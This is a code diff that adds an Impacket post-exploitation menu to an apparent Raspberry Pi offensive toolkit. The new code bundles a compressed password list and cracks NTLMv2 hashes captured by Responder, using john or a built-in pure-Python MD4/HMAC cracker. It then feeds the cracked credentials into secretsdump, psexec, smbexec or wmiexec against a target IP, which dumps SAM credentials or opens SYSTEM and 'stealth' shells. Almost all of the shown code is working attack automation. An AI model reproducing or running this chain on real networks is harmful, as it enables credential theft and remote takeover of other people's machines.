+        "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")
+
+    def ensure_wordlist():
+        """Build the 579-password wordlist for on-device cracking."""
+        if os.path.isfile(SMALL_WORDLIST):
+            return SMALL_WORDLIST
+        # Check for rockyou
+        if os.path.isfile(BUILTIN_WORDLIST):
+            return BUILTIN_WORDLIST
+        # Check for rockyou.gz
+        gz = BUILTIN_WORDLIST + ".gz"
+        if os.path.isfile(gz):
+            try:
+                subprocess.run(f"sudo gunzip -k {gz} 2>/dev/null", shell=True, timeout=60)
+                if os.path.isfile(BUILTIN_WORDLIST):
+                    return BUILTIN_WORDLIST
+            except: pass
+        # Decompress built-in wordlist (579 common passwords)
+        import base64, gzip as _gzip
+        os.makedirs(os.path.dirname(SMALL_WORDLIST), exist_ok=True)
+        raw = _gzip.decompress(base64.b64decode(_WORDLIST_B64))
+        with open(SMALL_WORDLIST, 'wb') as f:
+            f.write(raw)
+        return SMALL_WORDLIST
+
+    def load_cracked():
+        try:
+            with open(CRACKED_CACHE) as f: return json.load(f)
+        except: return {}
+
+    def save_cracked(cache):
+        try:
+            with open(CRACKED_CACHE, 'w') as f: json.dump(cache, f)
+        except: pass
+
+    def imp_quick_crack(stdscr):
+        """Crack NTLMv2 hashes on-device with john or hashcat."""
+        hashes = parse_responder_hashes()
+        if not hashes:
+            show_msg(stdscr, "No Responder hashes — run Responder first!", 7)
+            return None
+        # Check for john
+        john_path = None
+        for p in ["/usr/bin/john", "/usr/sbin/john", "/opt/john/run/john"]:
+            if os.path.isfile(p): john_path = p; break
+        if not john_path:
+            try:
+                r = subprocess.run("which john 2>/dev/null", shell=True,
+                                 capture_output=True, text=True, timeout=5)
+                if r.returncode == 0 and r.stdout.strip():
+                    john_path = r.stdout.strip()
+            except: pass
+        use_python_crack = False
+        if not john_path:
+            use_python_crack = True
+
+        # Pick wordlist
+        wl_choice = pick_list(stdscr, "Wordlist", [
+            ("Quick (built-in top passwords)", "quick"),
+            ("RockYou (full — slower on Pi)", "rockyou"),
+            ("Custom wordlist file", "custom"),
+        ])
+        if not wl_choice: return None
+
+        if wl_choice == "quick":
+            wordlist = ensure_wordlist()
+        elif wl_choice == "rockyou":
+            wordlist = ensure_wordlist()  # falls through to rockyou if available
+            if os.path.isfile(BUILTIN_WORDLIST):
+                wordlist = BUILTIN_WORDLIST
+            else:
+                show_msg(stdscr, "rockyou.txt not found, using built-in", 7)
+        elif wl_choice == "custom":
+            wordlist = get_input(stdscr, "Wordlist path")
+            if not wordlist or not os.path.isfile(wordlist):
+                show_msg(stdscr, "File not found!", 7)
+                return None
+
+        # Build a combined hash file for john
+        ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+        hash_file = f"{LOOT_DIR}/impacket/crack_input_{ts}.txt"
+        with open(hash_file, 'w') as f:
+            for h in hashes:
+                f.write(h['hash_line'] + '\n')
+
+        curses.endwin()
+        plog("red", "\n  ╔═══════════════════════════════╗")
+        plog("red", "  ║   Quick Crack                 ║")
+        plog("red", "  ╚═══════════════════════════════╝")
+        plog("blue", f"  Hashes  : {len(hashes)}")
+        plog("blue", f"  Wordlist: {os.path.basename(wordlist)}")
+        plog("yellow", "\n[*] Cracking — this may take a while on Pi Zero...")
+        plog("yellow", "[*] Ctrl+C to stop early\n")
+
+        cache = load_cracked()
+
+        if not use_python_crack:
+            # Try john first
+            cmd = f"{john_path} --format=netntlmv2 --wordlist={wordlist} {hash_file}"
+            plog("cyan", f"  $ {cmd}\n")
+            john_ok = True
+            try:
+                r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=600)
+                if r.stdout.strip(): plog("white", r.stdout.strip())
+                if r.stderr.strip():
+                    err = r.stderr.strip()
+                    if 'Unknown ciphertext format' in err or 'No such format' in err:
+                        plog("red", "\n[!] john doesn't support netntlmv2")
+                        plog("yellow", "    Falling back to Python cracker...\n")
+                        john_ok = False
+                        use_python_crack = True
+                    else:
+                        plog("yellow", err)
+            except subprocess.TimeoutExpired:
+                plog("yellow", "\n[!] Timed out after 10 min")
+            except KeyboardInterrupt:
+                plog("yellow", "\n[Stopped]")
+
+            if john_ok:
+                plog("blue", "\n[*] Results:\n")
+                try:
+                    r = subprocess.run(f"{john_path} --show --format=netntlmv2 {hash_file}",
+                                     shell=True, capture_output=True, text=True, timeout=30)
+                    output = r.stdout.strip()
+                    if output:
+                        plog("green", output)
+                        for line in output.split('\n'):
+                            if ':' in line and 'password hashes cracked' not in line.lower():
+                                parts = line.split(':')
+                                if len(parts) >= 2:
+                                    cache[parts[0]] = parts[1]
+                                    plog("green", f"\n  [CRACKED] {parts[0]} : {parts[1]}")
+                        save_cracked(cache)
+                    else:
+                        plog("yellow", "  No results from john — trying Python cracker...\n")
+                        use_python_crack = True
+                except:
+                    use_python_crack = True
+
+        if use_python_crack:
+            # Pure-Python NTLMv2 cracker — works without john
+            import hashlib, hmac, binascii, struct
+            def _md4(data):
+                """MD4 hash — tries hashlib first, falls back to pure Python."""
+                try:
+                    return hashlib.new('md4', data).digest()
+                except (ValueError, AttributeError):
+                    pass
+                # Pure-Python MD4 implementation
+                def _f(x,y,z): return (x&y)|((~x)&z)
+                def _g(x,y,z): return (x&y)|(x&z)|(y&z)
+                def _h(x,y,z): return x^y^z
+                def _lrot(x,n): return ((x<<n)|(x>>(32-n)))&0xffffffff
+                msg = bytearray(data)
+                orig_len = len(msg)
+                msg.append(0x80)
+                while len(msg) % 64 != 56: msg.append(0)
+                msg += struct.pack('<Q', orig_len*8)
+                a,b,c,d = 0x67452301,0xefcdab89,0x98badcfe,0x10325476
+                for i in range(0,len(msg),64):
+                    x = list(struct.unpack('<16I', bytes(msg[i:i+64])))
+                    aa,bb,cc,dd = a,b,c,d
+                    for j in [0,4,8,12]:
+                        a=_lrot((a+_f(b,c,d)+x[j])&0xffffffff,3)
+                        d=_lrot((d+_f(a,b,c)+x[j+1])&0xffffffff,7)
+                        c=_lrot((c+_f(d,a,b)+x[j+2])&0xffffffff,11)
+                        b=_lrot((b+_f(c,d,a)+x[j+3])&0xffffffff,19)
+                    for j in [0,1,2,3]:
+                        a=_lrot((a+_g(b,c,d)+x[j]+0x5a827999)&0xffffffff,3)
+                        d=_lrot((d+_g(a,b,c)+x[j+4]+0x5a827999)&0xffffffff,5)
+                        c=_lrot((c+_g(d,a,b)+x[j+8]+0x5a827999)&0xffffffff,9)
+                        b=_lrot((b+_g(c,d,a)+x[j+12]+0x5a827999)&0xffffffff,13)
+                    for j in [0,2,1,3]:
+                        a=_lrot((a+_h(b,c,d)+x[j]+0x6ed9eba1)&0xffffffff,3)
+                        d=_lrot((d+_h(a,b,c)+x[j+8]+0x6ed9eba1)&0xffffffff,9)
+                        c=_lrot((c+_h(d,a,b)+x[j+4]+0x6ed9eba1)&0xffffffff,11)
+                        b=_lrot((b+_h(c,d,a)+x[j+12]+0x6ed9eba1)&0xffffffff,15)
+                    a=(a+aa)&0xffffffff; b=(b+bb)&0xffffffff
+                    c=(c+cc)&0xffffffff; d=(d+dd)&0xffffffff
+                return struct.pack('<4I',a,b,c,d)
+            plog("blue", "[*] Python NTLMv2 cracker (no john needed)")
+            with open(wordlist) as f:
+                passwords = [l.strip() for l in f if l.strip()]
+            plog("blue", f"    {len(passwords)} passwords to try against {len(hashes)} hashes\n")
+            found = 0
+            try:
+                for hi, h in enumerate(hashes):
+                    hl = h['hash_line'].strip()
+                    # NTLMv2: user::domain:challenge:ntproof:rest_of_blob
+                    # Split on :: first to separate user from rest
+                    if '::' not in hl: continue
+                    user_raw, rest = hl.split('::', 1)
+                    rest_parts = rest.split(':')
+                    # rest_parts: [domain, challenge, ntproof, blob...]
+                    if len(rest_parts) < 4: continue
+                    domain = rest_parts[0]
+                    challenge = binascii.unhexlify(rest_parts[1])
+                    ntproof = rest_parts[2].lower()
+                    # Blob may contain colons if split wrong — rejoin
+                    blob = binascii.unhexlify(''.join(rest_parts[3:]))
+                    user_upper = user_raw.upper().encode('utf-16-le')
+                    domain_enc = domain.encode('utf-16-le')
+                    plog("cyan", f"  Hash {hi+1}/{len(hashes)}: {user_raw}")
+                    for pi, pw in enumerate(passwords):
+                        if pi % 50 == 0:
+                            print(f"\r    Testing {pi}/{len(passwords)}...", end='', flush=True)
+                        # NT hash of password
+                        nt = _md4(pw.encode('utf-16-le'))
+                        # NTLMv2 hash
+                        ntv2 = hmac.new(nt, user_upper + domain_enc, 'md5').digest()
+                        # NTProofStr
+                        proof = hmac.new(ntv2, challenge + blob, 'md5').hexdigest()
+                        if proof == ntproof:
+                            print(f"\r    {'':40}", end='\r')
+                            plog("green", f"  [CRACKED] {user_raw} : {pw}")
+                            cache[user_raw] = pw
+                            found += 1
+                            break
+                    else:
+                        print(f"\r    {'':40}", end='\r')
+                        plog("yellow", f"    Not cracked")
+            except KeyboardInterrupt:
+                plog("yellow", "\n[Stopped]")
+            save_cracked(cache)
+            plog("blue", f"\n[*] {found}/{len(hashes)} cracked")
+
+        # Clean up hash file
+        try: os.remove(hash_file)
+        except: pass
+
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+        return load_cracked()
+
+    def imp_crack_and_attack(stdscr):
+        """Full chain: pick hash → crack → choose exploit → go."""
+        cracked = load_cracked()
+        if not cracked:
+            # Try cracking first
+            cracked = imp_quick_crack(stdscr)
+        if not cracked:
+            show_msg(stdscr, "No cracked creds available", 7)
+            return
+        # Pick a cracked user
+        items = []
+        for user, pw in cracked.items():
+            items.append((f"{user} : {pw}", (user, pw)))
+        sel = pick_list(stdscr, "Pick Cracked Creds", items)
+        if not sel: return
+        user, pw = sel
+        # Find the matching hash to get domain + IP
+        hashes = parse_responder_hashes()
+        domain = ""
+        target_ip = ""
+        for h in hashes:
+            hu = h.get('user','').lower()
+            if hu == user.lower() or hu.split('\\')[-1] == user.lower():
+                domain = h.get('domain', '') or ""
+                target_ip = h.get('ip', '') or ""
+                break
+        if not target_ip:
+            target_ip = get_input(stdscr, "Target IP")
+        if not target_ip: return
+        # Pick exploit
+        if not check_install():
+            show_msg(stdscr, "Impacket not installed!", 7)
+            return
+        # Use domain from hash, or "." for local
+        disp_dom = domain if domain else "."
+        exploit = pick_list(stdscr, f"Attack {disp_dom}\\{user}@{target_ip}", [
+            ("SecretsDump (dump SAM/creds)", "secretsdump"),
+            ("PsExec (SYSTEM shell)", "psexec"),
+            ("SmbExec (stealth shell)", "smbexec"),
+            ("WmiExec (WMI shell)", "wmiexec"),
+        ])
+        if not exploit: return
+        # Impacket cred format: DOMAIN/user:pw or just ./user:pw for local
+        cred_str = f"{disp_dom}/{user}:{pw}"
+        tool_map = {
+            "secretsdump": "secretsdump.py",
+            "psexec": "psexec.py",
+            "smbexec": "smbexec.py",
+            "wmiexec": "wmiexec.py",
+        }
+        tool = find_tool(tool_map[exploit])
+        if not tool: show_msg(stdscr, f"{tool_map[exploit]} not found!", 7); return
+        cmd = f"python3 {tool} {cred_str}@{target_ip}"
+        ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+        curses.endwin()
+        plog("red", f"\n  ╔═══════════════════════════════╗")
+        plog("red", f"  ║   {exploit.upper().ljust(28)}║")
+        plog("red", f"  ╚═══════════════════════════════╝")
+        plog("blue", f"  Target : {target_ip}")
+        plog("blue", f"  Creds  : {disp_dom}\\{user}:****")
+        plog("yellow", f"\n[*] Launching {exploit}...\n")
+        if exploit == "secretsdump":
+            outfile = f"{LOOT_DIR}/impacket/{exploit}_{target_ip}_{ts}.txt"
+            cmd += f" 2>&1 | tee {outfile}"
+            try: subprocess.run(cmd, shell=True, timeout=120)
+            except subprocess.TimeoutExpired: plog("yellow", "\n[!] Timed out")
+            except KeyboardInterrupt: plog("yellow", "\n[Stopped]")
+        else:
+            try: pty.spawn(["bash", "-c", cmd])
+            except KeyboardInterrupt: plog("yellow", "\n[Stopped]")
+            except OSError: pass
+        plog("green", "\n[+] Done")
+        print("\nPress any key...")
+        wait_key()
+        stdscr.refresh(); curses.doupdate()
+
+    # ── Menu loop ──
+    while True:
+        installed = check_install()
+        menu = []
+        hash_count = len(parse_responder_hashes())
+        cracked_count = len(load_cracked())
+        menu.append((f"View Hashes ({hash_count} captured)", "hashes"))
+        menu.append((f"Quick Crack ({cracked_count} cracked)", "crack"))
+        if cracked_count > 0 and installed:
+            menu.append((f"Crack & Attack ({cracked_count} ready)", "crack_attack"))
+        if installed:
+            menu += [
+                ("SecretsDump (dump SAM/creds)", "secretsdump"),
+                ("PsExec (SYSTEM shell)", "psexec"),
+                ("SmbExec (stealth shell)", "smbexec"),
+                ("WmiExec (WMI shell)", "wmiexec"),
+                ("NTLM Relay (auto-relay)", "relay"),
+            ]
+        else:
+            menu.append(("⚠ Install Impacket", "install"))
+        action = pick_list(stdscr, "Impacket", menu)
+        if not action: return
+        if action == "install":
+            curses.endwin()
+            if install_impacket():
+                show_msg(stdscr, "Impacket installed!", 6)
+            else:
+                plog("red", "[!] Install failed — try manually:")
+                plog("blue", "    sudo pip install impacket --break-system-packages")
+                print("\nPress any key...")
+                wait_key()
+                stdscr.refresh(); curses.doupdate()
+        elif action == "hashes": imp_view_hashes(stdscr)
+        elif action == "crack": imp_quick_crack(stdscr)
+        elif action == "crack_attack": imp_crack_and_attack(stdscr)
+        elif action == "secretsdump": imp_secretsdump(stdscr)
+        elif action == "psexec": imp_exec(stdscr, "psexec")
+        elif action == "smbexec": imp_exec(stdscr, "smbexec")
+        elif action == "wmiexec": imp_exec(stdscr, "wmiexec")
+        elif action == "relay": imp_relay(stdscr)
+
 # ── Main Menu ──────────────────────────────────────────
 MAIN_MENU = [
     # ─── ATTACK ───
@@ -2840,6 +3847,7 @@ MAIN_MENU = [
     {"name": "SMB Spy",       "icon": "⌬", "desc": "SMB host discovery",    "fn": smbspy_menu},
     {"name": "Net Hunter",    "icon": "◎", "desc": "Enum + cred spray",     "fn": nethunter_menu},
     {"name": "Responder",     "icon": "☇", "desc": "LLMNR/NBT-NS poisoner",  "fn": responder_menu},
+    {"name": "Impacket",      "icon": "⛓", "desc": "Post-exploit/relay",     "fn": impacket_menu},
     # ─── RECON ───
     {"cat": "RECON"},
     {"name": "WiFi Radar",   "icon": "◉", "desc": "CSI presence detect",  "fn": radar_menu},
